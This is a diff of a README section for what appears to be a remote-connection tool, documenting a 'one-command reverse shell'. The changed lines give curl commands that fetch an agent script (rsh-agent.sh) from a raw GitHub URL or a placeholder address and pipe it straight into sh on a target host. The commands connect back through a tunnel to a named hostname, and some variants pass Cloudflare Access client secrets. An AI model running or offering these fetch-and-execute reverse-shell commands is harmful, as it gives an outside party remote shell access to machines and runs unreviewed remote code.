@@ -290,18 +290,18 @@ Map a public hostname (default `rsh.51pwn.com`) to a local listening port throug
 
 **GitHub side**: fill in the account / repo (leave blank for a random name) and click “One-click start & connect”. The workflow installs cloudflared, dials back through the tunnel and runs the pty agent; multiple runners produce multiple isolated web terminals.
 
-**Reverse shell from any host (no GitHub needed)**: click “Start listening” in the “One-command reverse shell” block, then on the target host run:
+**Reverse shell from any host (no GitHub needed)**: click “Start listening” in the “One-command reverse shell” block; the panel shows the command for the current service address. Replace `<RCM>` with an address the target host can reach (e.g. `http://192.168.1.10:8088`); outside mainland networks you can also use `https://raw.githubusercontent.com/hktalent/remote-connect-manager/main/scripts/rsh-agent.sh`.
 
 ```bash
 # default (rsh.51pwn.com)
-curl -fsSL https://raw.githubusercontent.com/hktalent/remote-connect-manager/main/scripts/rsh-agent.sh | sh
+curl -fsSL <RCM>/rsh-agent.sh | sh
 
 # custom hostname / local temp port: keep the env vars on the right side of the pipe
-curl -fsSL https://raw.githubusercontent.com/hktalent/remote-connect-manager/main/scripts/rsh-agent.sh \
+curl -fsSL <RCM>/rsh-agent.sh \
   | RSH_HOST=rsh.51pwn.com RSH_PORT=24433 sh
 
 # when the hostname is behind Cloudflare Access
-curl -fsSL https://raw.githubusercontent.com/hktalent/remote-connect-manager/main/scripts/rsh-agent.sh \
+curl -fsSL <RCM>/rsh-agent.sh \
   | CF_ACCESS_CLIENT_ID=<id> CF_ACCESS_CLIENT_SECRET=<secret> sh
 ```
 
